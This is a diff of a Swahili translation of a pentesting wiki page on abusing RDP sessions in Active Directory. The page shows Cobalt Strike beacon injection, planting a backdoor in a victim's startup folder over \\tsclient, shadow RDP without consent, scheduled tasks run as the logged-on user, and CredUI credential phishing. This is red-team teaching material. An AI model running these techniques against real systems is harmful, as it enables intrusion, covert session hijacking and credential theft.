@@ -1,12 +1,12 @@
-# Matumizi Mabaya ya Vikao vya RDP
+# <span class="translation-source-anchor" id="rdp-sessions-abuse"></span>Matumizi Mabaya ya Vipindi vya RDP
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## RDP Process Injection
+## <span class="translation-source-anchor" id="rdp-process-injection"></span>Uingizaji wa Mchakato kupitia RDP
 
-Ikiwa **kundi la nje** lina **ufikiaji wa RDP** kwenye **kompyuta** katika domain ya sasa, mshambuliaji anayeingilia kompyuta hiyo anaweza kusubiri hadi mwanachama wa kundi hilo aunganishe.
+Ikiwa **kikundi cha nje** kina **ufikiaji wa RDP** kwa **kompyuta** katika kikoa cha sasa, mshambulizi anayekiathiri kompyuta hiyo anaweza kusubiri mwanachama wa kikundi aunganishe.
 
-Mtumiaji akishaunganisha kupitia RDP, **mshambuliaji anaweza kuhamia kwenye session ya mtumiaji huyo** na kutumia vibaya ruhusa za mtumiaji huyo katika domain ya nje.
+Mtumiaji anapounganisha kupitia RDP, **mshambulizi anaweza kuhamia kwenye kipindi cha mtumiaji huyo** na kutumia vibaya ruhusa za mtumiaji huyo katika kikoa cha nje.
 
 ```bash
 # Supposing the group "External Users" has RDP access in the current domain
@@ -32,19 +32,19 @@ beacon> inject 4960 x64 tcp-local
 ## From that beacon you can just run powerview modules interacting with the external domain as that user
 ```
 
-Angalia **njia nyingine za kuiba sessions kwa kutumia tools nyingine** [**kwenye ukurasa huu.**](../../network-services-pentesting/pentesting-rdp.md#session-stealing)
+Angalia **njia nyingine za kuiba vipindi kwa kutumia zana nyingine** [**kwenye ukurasa huu.**](../../network-services-pentesting/pentesting-rdp.md#session-stealing)
 
-## Cross-Session Authentication Relay
+## <span class="translation-source-anchor" id="cross-session-authentication-relay"></span>Uelekezaji Upya wa Uthibitishaji Kati ya Vipindi
 
-**Console session au RDP session inayotumika** na mtumiaji mwingine wa domain pia inaweza kuwa kidokezo ikiwa una shell yenye privileges za chini kwenye host hiyo hiyo. Uamilishaji wa DCOM kati ya sessions unaweza kusababisha COM server inayofaa katika session hiyo shirikishi kufanya authentication, na tools kama RemotePotato0 au KrbRelay zinaweza kunasa au ku-relay authentication hiyo. Si lazima mtumiaji aliyeingia awe domain administrator: haki ya directory yenye upeo finyu, kama ruhusa ya kusoma managed password ya gMSA, inaweza kutosha kwa pivot nyingine.<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
+**Kipindi cha dashibodi au RDP kilicho hai** cha mtumiaji mwingine wa kikoa pia kinaweza kuwa kidokezo unapokuwa na ganda lenye mapendeleo ya chini kwenye seva pangishi hiyo hiyo. Uamilishaji wa DCOM kati ya vipindi unaweza kusababisha seva ya COM inayofaa katika kipindi hicho shirikishi kuthibitisha utambulisho wake, na zana kama RemotePotato0 au KrbRelay zinaweza kunasa au kuelekeza upya uthibitishaji huo. Si lazima mtumiaji aliyeingia awe msimamizi wa kikoa: haki finyu ya saraka, kama ruhusa ya kusoma nenosiri linalodhibitiwa la gMSA, inaweza kutosha kwa hatua nyingine ya kuhamia.<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
 
-Anza na session ID na utambulisho kutoka `query user`, `qwinsta`, au orodha ya sessions iliyopo ya winPEAS. Zichukulie kama **wagombea**, si uthibitisho wa njia ya relay. COM class, viwango vyake vya impersonation na authentication, ufikikaji wa session, uelekezaji wa firewall/OXID, ulinzi wa protocol lengwa, na haki halisi za principal aliyeingia—vyote ni muhimu. KrbRelay inaandika mifano ya LDAP, HTTP, SMB, na NTLM ya cross-session, lakini njia hizi hutegemea version na configuration. LDAP channel binding pia ni kizuizi kingine cha relay upande wa lengo. Hasa, mradi wa RemotePotato0 unasema kuwa hali yake ya awali ya exploit ya RPC-to-LDAP ilirekebishwa mwaka 2022; usihitimishe kuwa LDAP relay itafanikiwa kwa kuona session pekee.<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
+Anza kwa kutumia kitambulisho cha kipindi na utambulisho kutoka `query user`, `qwinsta`, au orodha iliyopo ya vipindi ya winPEAS. Zichukulie kama **vigezo vinavyowezekana**, si uthibitisho wa njia ya kuelekeza upya. Darasa la COM, viwango vyake vya uigaji na uthibitishaji, ufikikaji wa kipindi, uelekezaji wa ngome/OXID, ulinzi wa itifaki lengwa, na haki halisi za mtumiaji aliyeingia vyote ni muhimu. KrbRelay inaandika mifano ya LDAP, HTTP, SMB, na NTLM ya kati ya vipindi, lakini njia hizi hutegemea toleo na usanidi. Ufungamanisho wa chaneli ya LDAP ni kizuizi kingine cha kuelekeza upya kilicho upande wa lengo. Hasa, mradi wa RemotePotato0 unabainisha kuwa hali yake ya awali ya unyonyaji wa RPC-kuelekea-LDAP ilirekebishwa mwaka wa 2022; usihitimishe kuwa uelekezaji upya wa LDAP umefaulu kwa kutegemea tu kipindi kinachoonekana.<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
 
 ## RDPInception
 
-Mtumiaji akiingia kwenye mashine kupitia **RDP** huku **attacker** **akimsubiri**, attacker ataweza **kuingiza beacon kwenye RDP session ya mtumiaji**; na ikiwa **victim ali-mount drive yake** wakati wa kuingia kupitia RDP, **attacker anaweza kuifikia**.
+Mtumiaji akiingia kupitia **RDP kwenye mashine** ambako **mshambulizi** **anamngoja** , mshambulizi ataweza **kuingiza beacon katika kipindi cha RDP cha mtumiaji** na ikiwa **mwathiriwa aliunganisha hifadhi yake** wakati wa kuingia kupitia RDP, **mshambulizi anaweza kuifikia**.
 
-Katika hali hii unaweza tu **ku-compromise** **kompyuta ya awali ya victim** kwa kuandika **backdoor** kwenye **startup folder**.
+Katika hali hii unaweza tu **kuathiri** **kompyuta ya awali** ya **mwathiriwa** kwa kuandika **mlango wa nyuma** katika **folda ya kuanzisha**.
 
 ```bash
 # Wait til someone logs in:
@@ -78,19 +78,19 @@ beacon> cd \\tsclient\c\Users\<username>\AppData\Roaming\Microsoft\Windows\Start
 beacon> upload C:\Payloads\pivot.exe
 ```
 
-## Shadow RDP
+## <span class="translation-source-anchor" id="shadow-rdp"></span>RDP ya Kivuli
 
-Ikiwa wewe ni **local admin** kwenye host ambayo victim tayari ana **active RDP session**, unaweza kuweza **kuona/kudhibiti desktop hiyo bila kuiba password au kudump LSASS**.<sup>[[1]](#references)</sup>
+Ikiwa wewe ni **msimamizi wa ndani** kwenye seva pangishi ambako mwathiriwa tayari ana **kipindi cha RDP kilicho hai**, unaweza **kutazama/kudhibiti eneo-kazi hilo bila kuiba nenosiri au kutupa kumbukumbu ya LSASS**.<sup>[[1]](#references)</sup>
 
-Hili hutegemea policy ya **Remote Desktop Services shadowing** iliyohifadhiwa kwenye:<sup>[[2]](#references)</sup><sup>[[3]](#references)</sup>
+Hili hutegemea sera ya **kudhibiti kwa kivuli Huduma za Eneo-kazi la Mbali** iliyohifadhiwa katika:<sup>[[2]](#references)</sup><sup>[[3]](#references)</sup>
 
 ```text
 HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services\Shadow
 ```
 
-Thamani za kuvutia:
+Thamani zinazovutia:
 
-- `0`: Imezimwa
+- `0`: Disabled
 - `1`: `EnableInputNotify` (udhibiti, idhini ya mtumiaji inahitajika)
 - `2`: `EnableInputNoNotify` (udhibiti, **hakuna idhini ya mtumiaji**)
 - `3`: `EnableNoInputNotify` (kutazama pekee, idhini ya mtumiaji inahitajika)
@@ -108,55 +108,55 @@ quser /server:<HOST>
 mstsc /v:<HOST> /shadow:<SESSION_ID> /control /noconsentprompt /prompt
 ```
 
-Hili ni muhimu hasa pale mtumiaji mwenye haki za juu aliyeunganishwa kupitia RDP anapoacha desktop isiyofungwa, session ya KeePass, console ya MMC, session ya browser, au shell ya admin ikiwa wazi.
+Hili ni muhimu hasa pale mtumiaji mwenye haki za juu aliyeunganisha kupitia RDP anapoacha eneo-kazi ambalo halijafungwa, kipindi cha KeePass, dashibodi ya MMC, kipindi cha kivinjari au ganda la msimamizi vikiwa wazi.
 
-## Scheduled Tasks As Logged-On User
+## <span class="translation-source-anchor" id="scheduled-tasks-as-logged-on-user"></span>Majukumu Yaliyopangwa Kama Mtumiaji Aliyeingia
 
-Ikiwa wewe ni **local admin** na mtumiaji lengwa **ameingia kwa sasa**, Task Scheduler inaweza kuanzisha code **kama mtumiaji huyo bila nenosiri lake**.<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
+Ikiwa wewe ni **msimamizi wa ndani** na mtumiaji lengwa **ameingia kwa sasa**, Kipanga Ratiba ya Kazi kinaweza kuanzisha msimbo **kama mtumiaji huyo bila nenosiri lake**.<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
 
-Hii hugeuza session iliyopo ya mwathiriwa ya kuingia kuwa primitive ya utekelezaji:
+Hii hugeuza kipindi cha sasa cha mtumiaji cha kuingia kuwa njia ya kutekeleza msimbo:
 
 ```cmd
 schtasks /create /S <HOST> /RU "<DOMAIN\\user>" /SC ONCE /ST 00:00 /TN "Updater" /TR "cmd.exe /c whoami > C:\\Windows\\Temp\\whoami.txt"
 schtasks /run /S <HOST> /TN "Updater"
 ```
 
-Maelezo:
+Notes:
 
-- Ikiwa mtumiaji **hajaingia**, Windows kwa kawaida huhitaji nenosiri ili kuunda task inayoendeshwa kama mtumiaji huyo.
-- Ikiwa mtumiaji **ameingia**, task inaweza kutumia tena muktadha uliopo wa kuingia.
-- Hii ni njia ya kutekeleza vitendo vya GUI au kuzindua binaries ndani ya session ya mwathiriwa bila kugusa LSASS.
+- Ikiwa mtumiaji **hajaingia**, kwa kawaida Windows huhitaji nenosiri ili kuunda kazi itakayoendeshwa kama mtumiaji huyo.
+- Ikiwa mtumiaji **ameingia**, kazi inaweza kutumia tena muktadha uliopo wa kuingia.
+- Hii ni njia ya vitendo ya kutekeleza vitendo vya GUI au kuzindua programu katika kipindi cha mwathiriwa bila kugusa LSASS.
 
-## Matumizi Mabaya ya Kidokezo cha CredUI Kutoka Kwenye Session ya Mwathiriwa
+## <span class="translation-source-anchor" id="credui-prompt-abuse-from-the-victim-session"></span>Matumizi Mabaya ya Kidokezo cha CredUI Kutoka Katika Kipindi cha Mwathiriwa
 
-Ukiweza kutekeleza **ndani ya desktop shirikishi ya mwathiriwa** (kwa mfano kupitia **Shadow RDP** au **scheduled task inayoendeshwa kama mtumiaji huyo**), unaweza kuonyesha **kidokezo halisi cha Windows cha kuingiza credentials** kwa kutumia CredUI APIs na kuvuna credentials anazoingiza mwathiriwa.<sup>[[1]](#references)</sup>
+Ukishaweza kutekeleza msimbo **ndani ya eneo-kazi wasilianifu la mwathiriwa** (kwa mfano kupitia **Shadow RDP** au **kazi iliyopangwa inayoendeshwa kama mtumiaji huyo**), unaweza kuonyesha **kidokezo halisi cha Windows cha kuingiza kitambulisho** kwa kutumia API za CredUI na kuvuna vitambulisho vilivyoingizwa na mwathiriwa.<sup>[[1]](#references)</sup>
 
-APIs zinazohusika:
+API husika:
 
 - `CredUIPromptForWindowsCredentials`
 - `CredUnPackAuthenticationBuffer`
 
 Mtiririko wa kawaida:
 
-1. Anzisha binary ndani ya session ya mwathiriwa.
-2. Onyesha kidokezo cha uthibitishaji wa domain kinacholingana na chapa ya domain ya sasa.
-3. Fumbua auth buffer iliyorejeshwa.
-4. Thibitisha credentials zilizotolewa na, kwa hiari, endelea kuonyesha kidokezo hadi credentials halali ziingizwe.
+1. Zindua programu katika kipindi cha mwathiriwa.
+2. Onyesha kidokezo cha uthibitishaji wa kikoa kinacholingana na utambulisho wa chapa ya kikoa cha sasa.
+3. Fungua bafa ya uthibitishaji iliyorejeshwa.
+4. Thibitisha vitambulisho vilivyotolewa na, kwa hiari, endelea kuonyesha kidokezo hadi vitambulisho halali viingizwe.
 
-Hii ni muhimu kwa **phishing kwenye host** kwa sababu kidokezo kinaonyeshwa na Windows APIs za kawaida badala ya fomu bandia ya HTML.
+Hii ni muhimu kwa **hadaa kwenye kifaa** kwa sababu kidokezo huonyeshwa na API za kawaida za Windows badala ya fomu ghushi ya HTML.
 
-## Kuomba PFX Katika Muktadha wa Mwathiriwa
+## <span class="translation-source-anchor" id="requesting-a-pfx-in-the-victim-context"></span>Kuomba PFX Katika Muktadha wa Mwathiriwa
 
-Mbinu hiyo hiyo ya **scheduled-task-as-user** inaweza kutumika kuomba **certificate/PFX kama mwathiriwa aliyeingia**. Certificate hiyo inaweza kutumiwa baadaye kwa **uthibitishaji wa AD** kama mtumiaji huyo, hivyo kuepuka kabisa wizi wa nenosiri.<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
+Mbinu ileile ya **kazi iliyopangwa kama mtumiaji** inaweza kutumiwa kuomba **cheti/PFX kama mwathiriwa aliyeingia**. Cheti hicho kinaweza kutumiwa baadaye kwa **uthibitishaji wa AD** kama mtumiaji huyo, hivyo kuepuka kabisa kuiba nenosiri.<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
 
-Mtiririko wa juu juu:
+Mtiririko wa jumla:
 
-1. Pata **local admin** kwenye host ambayo mwathiriwa ameingia.
-2. Endesha mantiki ya enrollment/export kama mwathiriwa kwa kutumia **scheduled task**.
-3. Export PFX iliyopatikana.
-4. Tumia PFX kwa PKINIT / uthibitishaji wa AD unaotegemea certificate.
+1. Pata **haki za msimamizi wa ndani** kwenye kifaa ambacho mwathiriwa ameingia.
+2. Tekeleza mantiki ya uandikishaji/uuzaji nje kama mwathiriwa kwa kutumia **kazi iliyopangwa**.
+3. Hamisha **PFX** iliyopatikana.
+4. Tumia PFX kwa uthibitishaji wa AD unaotegemea PKINIT/cheti.
 
-Angalia kurasa za AD CS kwa matumizi mabaya yanayofuata:
+Tazama kurasa za AD CS kwa matumizi mabaya yanayofuata:
 
 {{#ref}}
 ad-certificates/account-persistence.md
@@ -164,15 +164,15 @@ ad-certificates/account-persistence.md
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [SensePost - Kutoka kwenye mitandao tambarare hadi kwenye domains zilizofungwa kwa kutumia tiering models](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
-- [2] [Microsoft Learn – Chaguo za `mstsc` za shadow-session](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
-- [3] [NetExec - Ombi la PR #465 la Shadow RDP plugin](https://github.com/Pennyw0rth/NetExec/pull/465)
-- [4] [NetExec - Moduli ya schtask_as](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/schtask_as.py)
-- [5] [NetExec - Ombi la PR #908 la kuomba PFX kupitia scheduled task](https://github.com/Pennyw0rth/NetExec/pull/908)
-- [6] [RemotePotato0 - Uanzishaji wa DCOM kati ya sessions na vikwazo vya sasa](https://github.com/antonioCoco/RemotePotato0)
-- [7] [KrbRelay - Mifano ya relay kati ya sessions na mahitaji ya CLSID](https://github.com/cube0x0/KrbRelay)
-- [8] [Microsoft - Amri ya query session](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/query-session)
-- [9] [Microsoft - Sifa ya ms-DS-GroupMSAMembership](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [10] [Microsoft - LDAP channel binding na ulinzi dhidi ya relay](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
+- [1] [SensePost - Kutoka mitandao tambarare hadi vikoa vilivyofungwa kwa kutumia miundo ya upangaji wa viwango](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
+- [2] [Microsoft Learn – chaguo za kipindi kivuli cha `mstsc`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
+- [3] [NetExec - Ombi la PR #465 la programu-jalizi ya Shadow RDP](https://github.com/Pennyw0rth/NetExec/pull/465)
+- [4] [NetExec - moduli ya schtask_as](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/schtask_as.py)
+- [5] [NetExec - Ombi la PR #908 la PFX kupitia kazi iliyoratibiwa](https://github.com/Pennyw0rth/NetExec/pull/908)
+- [6] [RemotePotato0 - uanzishaji wa DCOM kati ya vipindi na vikwazo vya sasa](https://github.com/antonioCoco/RemotePotato0)
+- [7] [KrbRelay - mifano ya uelekezaji upya kati ya vipindi na mahitaji ya CLSID](https://github.com/cube0x0/KrbRelay)
+- [8] [Microsoft - amri ya kuuliza kipindi](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/query-session)
+- [9] [Microsoft - sifa ya ms-DS-GroupMSAMembership](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
+- [10] [Microsoft - uunganishaji wa chaneli ya LDAP na ulinzi dhidi ya uelekezaji upya](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
 
 {{#include ../../banners/hacktricks-training.md}}
